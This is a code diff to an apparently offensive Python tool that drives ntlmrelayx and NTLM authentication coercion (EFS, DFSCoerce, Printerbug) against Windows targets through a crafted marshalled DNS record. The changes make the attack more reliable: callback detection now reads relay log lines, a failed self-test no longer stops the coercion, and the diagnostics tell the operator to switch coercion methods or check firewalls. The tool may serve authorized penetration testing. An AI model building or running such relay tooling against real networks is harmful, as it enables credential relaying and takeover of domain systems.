@@ -39,6 +39,11 @@ Round 2 fixes (after live test):
      the marshalled-name callback doesn't, the problem is the record name or a patched
      target, not the coercion/transport. Ends the "hangs on waiting for callback" guessing.
 
+ 16. Self-test callback detection now uses the RelayMonitor's own sighting of
+     "Received connection from ..." lines instead of the 2s-polling ss monitor —
+     callbacks can live <0.5s and were being missed, causing false self-test failures.
+     A failed self-test now warns and CONTINUES to the real coercion instead of exiting.
+
 Cross-platform: works on Linux (Kali) and Windows (PowerShell).
 """
 import sys
@@ -472,6 +477,13 @@ class RelayMonitor(threading.Thread):
         self.relay_failures = 0
         self._hinted_network_auth = False
         self._hinted_local_ctx = False
+        # Peer IPs seen in "Received connection from ..." lines — the reliable
+        # callback signal (the ss-polling ConnectionMonitor misses short-lived
+        # connections; ntlmrelayx sees every one).
+        self.connections = set()
+        # Set by main() when the plain-listener self-test failed — refines the
+        # "no callback" diagnosis.
+        self.selftest_failed = False
 
     def _advance(self, new_stage, detail=""):
         if new_stage > self.stage:
@@ -535,6 +547,10 @@ class RelayMonitor(threading.Thread):
 
         log(proto, "<<", f"{color}{line}{C.RST}")
 
+        cm = re.search(r"received connection from ([\d.]+)", low)
+        if cm:
+            self.connections.add(cm.group(1))
+
         self._classify_auth_outcome(line)
 
         if "servers started" in low or "setting up smb server" in low:
@@ -588,10 +604,15 @@ class RelayMonitor(threading.Thread):
             diag.append(("ntlmrelayx never started", C.RED))
         elif self.stage == self.STAGE_LISTENING:
             diag.append(("No NTLM callback ever arrived on port 445", C.RED))
-            diag.append(("The coercion failed silently, or the DNS record is pointing to the wrong IP.", C.YELLOW))
-            diag.append(("Re-run with --coercion-selftest: it fires a plain-listener coercion first.", C.CYAN))
-            diag.append(("If THAT callback arrives, coercion is fine and the marshalled record name is the problem.", C.CYAN))
-            diag.append(("Verify the record with: dig +short <record>.<domain> @DC_IP", C.DIM))
+            if self.selftest_failed:
+                diag.append(("The plain-IP self-test ALSO failed — so the marshalled DNS name is NOT the problem.", C.YELLOW))
+                diag.append(("Coercion/transport is broken: try -M DFSCoerce or -M Printerbug, check creds", C.CYAN))
+                diag.append(("and any firewall between the target and your port 445.", C.CYAN))
+            else:
+                diag.append(("The coercion failed silently, or the DNS record is pointing to the wrong IP.", C.YELLOW))
+                diag.append(("Re-run with --coercion-selftest: it fires a plain-listener coercion first.", C.CYAN))
+                diag.append(("If THAT callback arrives, coercion is fine and the marshalled record name is the problem.", C.CYAN))
+                diag.append(("Verify the record with: dig +short <record>.<domain> @DC_IP", C.DIM))
         elif self.stage == self.STAGE_CALLBACK:
             diag.append((f"Callback arrived but relay auth failed ({self.relay_failures}/{self.relay_attempts} attempts)", C.RED))
             if "REFLECTION_NETWORK_AUTH" in self.errors:
@@ -1491,20 +1512,23 @@ def main():
             run_coercion(args.coerce_target, domain, user, args.password, args.method,
                          listener=args.attacker_ip)
 
-            got_callback = any(peer.split(":")[0] == args.coerce_target
-                               for peer in conn_monitor.seen)
+            # RelayMonitor sees every connection ntlmrelayx handles, even sub-second
+            # ones the ss-polling ConnectionMonitor misses.  Check it first.
+            got_callback = (args.coerce_target in relay_monitor.connections or
+                            any(peer.split(":")[0] == args.coerce_target
+                                for peer in conn_monitor.seen))
             if got_callback:
                 log("INFO", "ok", f"{C.GREEN}{C.BOLD}Self-test callback arrived — coercion + transport are GOOD.{C.RST}", C.GREEN)
                 log("INFO", "..", "If the real (marshalled-name) callback now fails to arrive, the cause is the")
                 log("INFO", "..", "DNS record itself or a patched target — NOT the coercion.", C.YELLOW)
                 log_result("Coercion self-test (plain listener)", True)
             else:
-                log("FAIL", "!!", f"{C.BG_RED}{C.WHITE} Self-test callback NEVER arrived {C.RST}", C.RED)
-                log("FAIL", "..", "The problem is NOT the long DNS name — coercion itself is failing.", C.RED)
-                log("FAIL", "..", "Check: EFS service on target, creds, firewall between target and your :445.", C.YELLOW)
+                relay_monitor.selftest_failed = True
+                log("FAIL", "!!", f"{C.BG_RED}{C.WHITE} Self-test callback did not arrive {C.RST}", C.RED)
+                log("FAIL", "..", "This points at coercion/transport (EFS/DFS service, creds, firewall) rather", C.RED)
+                log("FAIL", "..", "than the DNS record.  NOTE: this method may just not call back to a plain IP —", C.YELLOW)
+                log("FAIL", "..", "continuing to the real coercion anyway; its result is the verdict that counts.", C.YELLOW)
                 log_result("Coercion self-test (plain listener)", False, "no callback")
-                print_summary(relay_monitor)
-                sys.exit(1)
 
         run_coercion(args.coerce_target, domain, user, args.password, args.method)
 
